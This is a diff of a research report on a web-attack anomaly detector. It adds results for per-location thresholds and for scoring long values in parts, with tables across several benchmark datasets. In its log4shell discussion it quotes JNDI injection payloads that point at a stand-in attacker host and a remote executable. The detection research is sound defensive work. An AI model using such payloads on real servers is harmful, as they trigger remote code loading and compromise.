@@ -6,7 +6,8 @@ Results of steps M1–M3 of the [model plan](model-plan.md): v1 and v2 on 3 Dece
 [seed runs](#seed-runs) come from `data/processed/model/seeds-v{2,3}/manifest.json`, and the
 [ablations](#ablations-one-change-at-a-time) from `data/processed/model/ablation-v3-*/` and
 `data/processed/model/ablations-v3/manifest.json`, and [step B1](#step-b1-http-urls-and-standard-header-values)
-from `data/processed/model/b1-*/manifest.json`.
+from `data/processed/model/b1-*/manifest.json`, and [steps B2 and B3](#steps-b2-and-b3-a-threshold-for-each-location-long-values-in-parts)
+from `data/processed/model/b2-*/` and `b3-*/`.
 
 ## How to read the tables
 
@@ -628,6 +629,162 @@ data from the training sites and from the HTTP standards, validation shows no me
 and they remove known false-alarm causes. From now on, compare SR-BH detection only with runs
 that have the `http://` fix: the v3 SR-BH detection (72%) counted requests that the model found
 through a normal cookie.
+
+## Steps B2 and B3: a threshold for each location, long values in parts
+
+Steps B2 and B3 of the [improvement plan](improvement-plan.md), 5 December 2026. Both change
+only the scoring: no new training set and no training. `scripts/scoring_runs.py` scores the 5
+seed models of `b1-both` (v3 with the two B1 fixes, the base of these steps) again, and for B2
+also the 5 models of `seeds-v3`. The numbers come from
+`data/processed/model/b2-location-thresholds{,-v3}/`, `b3-long-parts-{window,split}/` and the
+comparisons `b2-b3-vs-b1/`, `b2-b3-vs-b1-request/` and `b2-vs-v3/` (each a `manifest.json`).
+Commands: [scoring runs](model-plan.md#scoring-runs-steps-b2-and-b3).
+
+The check: the script also scores in the way of `seed_runs.py`. All 1,264 compared numbers
+(thresholds and results of both threshold methods, all sets and seeds) are equal to the
+manifests of `b1-both` and of `seeds-v3`.
+
+### What the two steps do
+
+- **B2, a threshold for each location.** The budget of the one threshold is shared among the
+  locations. With the one threshold (method distinct), 16–35 of the 76,217 distinct normal
+  validation values (option C) are above the threshold, depending on the seed. B2 allows the
+  same number, but each location gets the same share of its own distinct values above its
+  threshold: 0.025–0.050% of them. A location with fewer than 2,000 distinct normal values
+  (body-raw, referer-host, -path and -query) takes the threshold of all values together. A
+  request is an alarm when one of its fields is above the threshold of its location. With the
+  method "request", all location thresholds move by the same amount, so that 1% of the normal
+  validation requests are above.
+- **B3, long values in parts.** A value of more than 100 characters is also scored in parts,
+  and the field gets the highest score of the value and its parts. Two methods
+  (`scripts/value_parts.py`): **window**, windows of 100 characters with half overlap; and
+  **split**, parts cut at `&`, `;`, `,` and white space, joined again up to 100 characters,
+  with each `${...}` expression as a part alone. At most 64 parts for each value. The
+  thresholds are set again with the parts.
+
+### Results: the mean of the 5 seeds
+
+Threshold method distinct (the v3 method). Each cell is detection / false alarms in %:
+
+| Set | Option | `b1-both` | B2 | B3 window | B3 split |
+|---|---|---|---|---|---|
+| Validation | C | 98.44 / 1.22 | 98.62 / 1.91 | 97.25 / 0.37 | 97.52 / 0.39 |
+| Validation | B | 98.64 / 1.63 | 98.83 / 2.08 | 97.35 / 0.43 | 97.62 / 0.41 |
+| Injected test | C | 98.85 / 0.30 | 99.01 / 0.49 | 97.69 / 0.21 | 97.89 / 0.29 |
+| ModSec-WP | C | 91.91 / 0.97 | 93.39 / 3.40 | 82.67 / 0.19 | 83.95 / 0.19 |
+| ECML | C | 92.23 / 10.86 | 97.46 / 73.71 | 86.70 / 4.76 | 87.78 / 5.16 |
+| ECML | B | 88.68 / 9.51 | 96.58 / 80.36 | 83.22 / 4.13 | 84.36 / 4.45 |
+| SR-BH X-WAD | C | 42.29 / 0.31 | 46.42 / 8.63 | 38.43 / 0.17 | 40.09 / 0.21 |
+| ATRDF | C | 35.79 / 0.04 | 37.53 / 0.47 | 33.55 / 0.07 | 33.68 / 0.07 |
+| ATRDF log4shell (detection) | C | 0.7 | 6.0 | 0.3 | 0.6 |
+| CSIC | C | 18.36 / 0.02 | 83.22 / 80.00 | 16.13 / 0.00 | 16.25 / 0.00 |
+| ModSecurity logs (detection) | C | 24.93 | 32.80 | 11.07 | 12.01 |
+
+How well each variant ranks the requests (option C): AUC, and the detection at 1% false alarms
+with the threshold on the test set itself:
+
+| Set | `b1-both` | B2 | B3 window | B3 split |
+|---|---|---|---|---|
+| Validation AUC | 0.9984 | 0.9977 | 0.9982 | 0.9983 |
+| ModSec-WP AUC / det. at 1% | 0.9895 / 92.63 | 0.9784 / 80.40 | 0.9897 / 92.98 | 0.9899 / 93.02 |
+| ECML AUC / det. at 1% | 0.9617 / 68.94 | 0.9301 / 64.01 | 0.9630 / 69.55 | 0.9632 / 70.23 |
+| SR-BH X-WAD AUC / det. at 1% | 0.8541 / 47.22 | 0.8138 / 34.82 | 0.8191 / 48.34 | 0.8266 / 48.66 |
+| ATRDF AUC / det. at 1% | 0.7855 / 38.61 | 0.7371 / 38.50 | 0.7890 / 38.15 | 0.7981 / 38.55 |
+| CSIC AUC | 0.6091 | 0.5847 | 0.6091 | 0.6091 |
+
+With the method request (1% of the normal validation requests), option C:
+
+| Set | `b1-both` | B2 | B3 window | B3 split |
+|---|---|---|---|---|
+| Validation | 98.37 / 0.50 | 98.11 / 0.41 | 98.43 / 0.81 | 98.44 / 0.75 |
+| ModSec-WP | 91.72 / 0.92 | 90.43 / 3.26 | 90.78 / 0.97 | 90.23 / 0.98 |
+| ECML | 91.42 / 10.52 | 93.84 / 45.04 | 91.18 / 9.70 | 91.37 / 9.87 |
+| SR-BH X-WAD | 41.47 / 0.42 | 41.99 / 4.99 | 43.97 / 0.42 | 44.70 / 0.46 |
+| ATRDF | 34.93 / 0.03 | 35.17 / 0.01 | 34.96 / 0.13 | 35.25 / 0.23 |
+| CSIC | 18.45 / 0.01 | 32.62 / 20.00 | 18.33 / 0.01 | 18.33 / 0.01 |
+
+### Effects (variant minus `b1-both`), option C, method distinct
+
+Paired by seed, in points: mean (lowest to highest) and the number of seeds with the sign of the
+mean. **Bold** means clear: at least 4 of 5 seeds agree in sign and the mean is larger than the
+seed spread of `b1-both` (last row).
+
+| Variant | Validation det. | Validation FA | ModSec-WP det. | ECML FA | SR-BH X-WAD FA | SR-BH X-WAD det. at 1% FA | ATRDF log4shell det. | CSIC FA | ModSecurity logs det. |
+|---|---|---|---|---|---|---|---|---|---|
+| B2 | +0.18 (−0.04 to +0.64) 3/5 | +0.68 (+0.04 to +1.25) 5/5 | +1.48 (−0.37 to +3.81) 4/5 | **+62.85 (+34.87 to +84.01) 5/5** | **+8.32 (+4.50 to +13.12) 5/5** | **−12.40 (−18.34 to −6.95) 5/5** | **+5.32 (+2.90 to +6.94) 5/5** | **+79.98 (−0.02 to +100.00) 4/5** | +7.87 (+0.12 to +14.93) 5/5 |
+| B3 window | **−1.19 (−1.80 to −0.95) 5/5** | −0.85 (−1.63 to −0.03) 5/5 | **−9.24 (−12.20 to −2.75) 5/5** | −6.10 (−7.93 to −3.58) 5/5 | **−0.14 (−0.18 to −0.09) 5/5** | +1.12 (−0.06 to +2.81) 4/5 | −0.32 (−0.68 to +0.00) 4/5 | −0.02 (−0.03 to +0.00) 4/5 | −13.87 (−26.15 to −8.17) 5/5 |
+| B3 split | **−0.93 (−1.35 to −0.71) 5/5** | −0.83 (−1.60 to +0.00) 4/5 | **−7.97 (−12.41 to −2.83) 5/5** | −5.70 (−7.41 to −3.11) 5/5 | −0.10 (−0.15 to −0.03) 5/5 | +1.43 (−0.02 to +3.22) 4/5 | −0.05 (−0.19 to +0.12) 3/5 | −0.01 (−0.02 to +0.00) 4/5 | −12.92 (−22.89 to −7.61) 5/5 |
+| `b1-both` seed spread | 0.67 | 2.15 | 2.24 | 7.49 | 0.12 | 9.88 | 1.16 | 0.03 | 22.82 |
+
+AUC and the ranking at 1% false alarms on the set, option C:
+
+| Variant | Validation AUC | ModSec-WP AUC | ECML AUC | CSIC AUC | ModSec-WP det. at 1% | ECML det. at 1% |
+|---|---|---|---|---|---|---|
+| B2 | **−0.0007 5/5** | **−0.0111 5/5** | **−0.0316 5/5** | **−0.0244 5/5** | **−12.23 5/5** | **−4.93 5/5** |
+| B3 window | −0.0002 5/5 | +0.0002 3/5 | +0.0013 5/5 | 0.0000 | +0.35 5/5 | +0.60 5/5 |
+| B3 split | −0.0001 5/5 | +0.0005 4/5 | +0.0015 5/5 | 0.0000 | +0.39 5/5 | +1.29 5/5 |
+| `b1-both` seed spread | 0.0005 | 0.0026 | 0.0174 | 0.0174 | 4.55 | 4.37 |
+
+With the method request, no B3 effect is clear on any set, and B2 has the same clear false-alarm
+rises (ECML +34.5, SR-BH X-WAD +4.6). B2 on the `seeds-v3` models (`b2-vs-v3`) gives the same
+picture: ECML false alarms 11.1% → 92.0% (+80.8, clear), SR-BH X-WAD +5.6 (clear), ModSec-WP
++3.1 (clear), and lower AUC on all test sets.
+
+### What B2 shows
+
+We looked at the test-set errors for this analysis (the top fields of the B2 false alarms of
+seed 2026 on 8,000 normal requests of ECML, CSIC and SR-BH). No choice used a test set.
+
+1. **The header threshold falls far below the one threshold.** Option C, distinct: header
+   −1.82 to 0.59 over the seeds; the one threshold 0.90 to 3.16; query, cookie and body-json
+   0.46 to 3.63. The normal validation headers have few distinct values (5,992 in 15,000
+   requests), and the model scores them low. So the share of the header values above the
+   threshold is reached at a very low score.
+2. **So every header value that validation does not have becomes an alarm.** In seed 2026,
+   the header is the top field of 6,806 of the 7,400 ECML false alarms (mostly
+   `Cookie2: $Version="0"` to `"9"`, also `"1"`, which the B1 header values have), and of all
+   8,000 CSIC false alarms (all 8,000 have the same old Konqueror User-Agent). ECML false alarms
+   go from 10.9% to 73.7%, CSIC from 0.02% to 80% (100% in 4 seeds), SR-BH X-WAD from 0.3% to
+   8.6%. The detection rises only because almost everything is an alarm.
+3. **The ranking becomes worse.** The AUC falls on all sets (clear on validation, ModSec-WP,
+   ECML and CSIC), and the detection at 1% false alarms on the set falls on ModSec-WP (−12.2)
+   and SR-BH (−12.4), clear.
+4. **Validation shows the problem only a little:** +0.68 points of false alarms (5/5, not
+   clear), because a header value above its threshold is in many requests.
+
+Verdict: **do not take B2.** A threshold for each location needs normal validation data that
+shows the variety of each location. Our validation data has this for query, cookie and body
+values, not for headers.
+
+### What B3 shows
+
+1. **B3 does not fix ATRDF log4shell** (0.7% → 0.3% window, 0.6% split; not measurable). The
+   plan expected that the payload alone scores high. This is true for a short payload, but not
+   for the ATRDF payloads. These have a long web address inside the expression, for example
+   `${jndi:ldaphttps://<site>/uploads/<hash>.exe}`, and the model scores normal web
+   addresses low. Over 400 ATRDF payloads, the median score of the expression alone is −2.5 to
+   0.0 (per seed), below all thresholds; the split part gives the same scores. A short
+   `${jndi:ldap://evil.example.com/a}` scores 2.4–5.1. The training set has only 98 log4shell
+   rows, mostly with `fake.domain` and 4 with `http`. The B1 fixes probably also lowered the
+   log4shell scores (the `http://` URLs make web addresses look normal): the same short payload scored 5.5–6.7 with the `seeds-v3` models (0.4–3.5
+   points more, mean 2.2).
+2. **With the method distinct, the parts raise the thresholds** (option C, seed 2026: 1.34 →
+   2.62 window, 2.45 split): parts of long normal values (cookies, JSON bodies) score higher
+   than the whole values. So detection falls on all sets: validation −1.2 / −0.9 (clear),
+   ModSec-WP −9.2 / −8.0 (clear), ECML −5.5 / −4.5. False alarms also fall (ECML −6.1 / −5.7,
+   not measurable).
+3. **At the same validation false-alarm rate (method request), nothing changes measurably.**
+   The ranking at 1% false alarms on the set rises a little on ModSec-WP, ECML and SR-BH (ECML
+   +0.6 / +1.3, SR-BH +1.1 / +1.4), always inside the seed spread.
+4. **Window or split, chosen on validation: split.** It loses less validation detection with
+   the method distinct (−0.93 against −1.19) and has the same results with the method request.
+   The difference between the two is small.
+5. **Cost:** the parts add 60–65% more scored entries on validation (each method), and the
+   scoring of ATRDF took about three times as long (217 s → 629 s, both methods together, with
+   864 million characters in the distinct values).
+
+Verdict: **do not take B3 now.** It does not fix the problem it was for, and with the v3
+threshold method it costs detection. The log4shell problem is in the training data (step B4).
 
 ## v3 findings
 
